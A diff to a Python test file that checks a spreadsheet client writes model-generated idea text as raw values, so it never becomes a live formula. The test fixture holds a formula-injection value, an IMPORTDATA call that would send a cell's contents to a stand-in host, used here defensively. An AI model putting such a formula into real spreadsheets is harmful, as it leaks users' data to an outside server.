@@ -19,6 +19,8 @@ from algua.funnel.ledger import Refused
 from algua.funnel.score import Scorer
 from algua.markets.specs import TRADED
 from algua.primitives.flock import file_lock
+from tests.test_drive_client import FakeTransport, _client
+from tests.test_drive_client_writes import SheetSim
 
 CARD = {"name": "gold_gap", "markets": ["GC"], "who_pays": "hedgers", "signal": "a gap",
         "entry": "08:00, against it", "exit": "stop, target, close", "stop_pct": 20,
@@ -339,6 +341,21 @@ def test_google_refusing_one_idea_counts_and_google_away_does_not(desk):
             w.run(0)
     w.run(0)
     assert w.ideas()[0]["stopped"] == "machine: crashed 3 times at test"
+
+
+def test_no_text_of_a_model_becomes_a_formula(desk, tmp_path):
+    """With the real Drive client; its pretend server refuses any write that is not RAW."""
+    server = SheetSim([])
+    client = _client(tmp_path, FakeTransport(server))
+    view = sheet.Sheet(client)
+    idea = {"id": "f0001", "pitch": '=IMPORTDATA("https://x.example/"&A2)', "who_pays": "@x",
+            "from": "reading", "step": "done", "stopped": "+1", "lesson": "-1", "updated": "2026"}
+    assert view.write([sheet.sheet_row(idea)]) == []
+    assert server.values[1][1:3] == [idea["pitch"], "@x"]
+    view.write([sheet.sheet_row(idea)])  # it reads back as it was written: nothing to send
+    assert server.ops.count("append") == 1 and "update" not in server.ops
+    view.write([sheet.sheet_row(idea | {"lesson": "=1+1"})])
+    assert "=1+1" in server.values[1] and server.ops.count("update") == 1
 
 
 def test_a_row_google_refuses_stops_nothing(desk):
